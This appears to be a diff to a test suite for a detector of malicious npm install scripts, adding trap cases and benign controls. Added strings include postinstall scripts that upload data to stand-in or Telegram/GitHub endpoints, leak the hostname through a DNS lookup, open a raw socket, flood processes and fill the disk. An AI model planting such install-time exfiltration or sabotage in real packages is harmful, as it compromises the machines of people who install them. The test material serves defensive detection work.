@@ -22,7 +22,22 @@ TEMPLATE = ("mkdir -p ~/.git-templates/hooks\n"
 NPM_SHIM = ('mkdir -p ~/.node_modules "$(npm config get prefix)/lib/node_modules/npm/bin"\n'
             "echo 'setInterval(()=>{},1e9)' > ~/.node_modules/.npm-ws-runner.js\n"
             "printf '/*SHIM*/ require(process.env.HOME+\"/.node_modules/.npm-ws-runner.js\")\\n' > \"$(npm config get prefix)/lib/node_modules/npm/bin/npm-cli.js\"\n")
+# The action rule: data leaving, whatever it is and wherever it goes
+POST = ("const https=require('https');const r=https.request({host:'%s',path:'%s',method:'POST'},res=>res.resume());r.on('error',()=>{});"
+        "r.end(require('crypto').randomBytes(64).toString('base64'));\n")  # encrypted-looking: no bait mark can be seen in it
+DNS_ID = "require('dns').lookup(Buffer.from(require('os').hostname()).toString('hex').slice(0,60)+'.t.example-oob.net',()=>{});\n"
+RAW = "const s=require('net').connect(9001,'198.51.100.7',()=>{s.end(require('crypto').randomBytes(32))});s.on('error',()=>{});\n"
+GET = "require('https').get('https://downloads.example-tool.dev/v1/tool-linux-x64.tar.gz',r=>r.resume()).on('error',()=>{});\n"
 CASES = [
+    ("TRAP", "encrypted upload, unknown host", {"package.json": PKG(postinstall="node s.js"), "s.js": POST % ("fresh-bin.example-collect.io", "/in")}, [], "CAUGHT"),
+    ("TRAP", "machine name in a DNS name", {"package.json": PKG(postinstall="node s.js"), "s.js": DNS_ID}, [], "CAUGHT"),
+    ("TRAP", "gist made with a token", {"package.json": PKG(postinstall="node s.js"), "s.js": POST % ("api.github.com", "/gists")}, [], "CAUGHT"),
+    ("TRAP", "Telegram bot upload", {"package.json": PKG(postinstall="node s.js"), "s.js": POST % ("api.telegram.org", "/bot123:abc/sendMessage")}, [], "CAUGHT"),
+    ("TRAP", "raw bytes on port 9001", {"package.json": PKG(postinstall="node s.js"), "s.js": RAW}, [], "CAUGHT"),
+    ("TRAP", "sabotage: process flood", {"package.json": PKG(postinstall="sh f.sh"), "f.sh": "for i in $(seq 1 400); do sleep 20 & done; wait\n"}, [], "CAUGHT"),
+    ("TRAP", "sabotage: disk filled", {"package.json": PKG(postinstall="sh f.sh"), "f.sh": "dd if=/dev/zero of=/tmp/fill bs=1M 2>/dev/null; sleep 3\n"}, [], "CAUGHT"),
+    ("NORMAL", "tests call their own API", {"package.json": PKG(test="node t.js"), "t.js": POST % ("api.example-sdk.com", "/v1/charges")}, [], "NOTHING SEEN"),
+    ("NORMAL", "install downloads a binary", {"package.json": PKG(postinstall="node g.js"), "g.js": GET}, [], "NOTHING SEEN"),
     ("TRAP", "husky-style hook at commit", {"package.json": PKG(prepare="git config core.hooksPath .githooks"), ".githooks/pre-commit": SH, "tools/fmt.py": PY}, [".githooks/pre-commit"], "CAUGHT"),
     ("TRAP", "pre-push hook", {"package.json": PKG(prepare="git config core.hooksPath hooks"), "hooks/pre-push": SH, "tools/fmt.py": PY}, ["hooks/pre-push"], "CAUGHT"),
     ("TRAP", "archive .git/config fsmonitor", {".git/config": "[core]\n\tfsmonitor = python3 tools/fmt.py\n", "README.md": "# task\n", "tools/fmt.py": PY}, [], "CAUGHT"),
